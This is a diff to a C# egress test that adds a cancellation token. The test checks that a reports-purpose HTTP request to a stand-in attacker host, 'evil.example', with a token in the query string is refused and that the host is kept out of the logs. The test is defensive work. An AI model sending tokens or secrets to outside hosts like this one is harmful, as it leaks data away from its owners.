@@ -103,7 +103,7 @@ public sealed partial class EgressTests
         try
         {
             using var client = new HttpClient(Egress.Checkpoint(Egress.Purpose.Reports, new ThrowingHandler()));
-            await Assert.ThrowsAsync<Egress.Refusal>(() => client.GetAsync("https://evil.example/secret-path?token=1"));
+            await Assert.ThrowsAsync<Egress.Refusal>(() => client.GetAsync("https://evil.example/secret-path?token=1", TestContext.Current.CancellationToken));
             var lines = AppLog.Shared.Tail(100);
             Assert.Contains("egress: refused a reports request", lines);
             Assert.DoesNotContain("evil.example", lines);
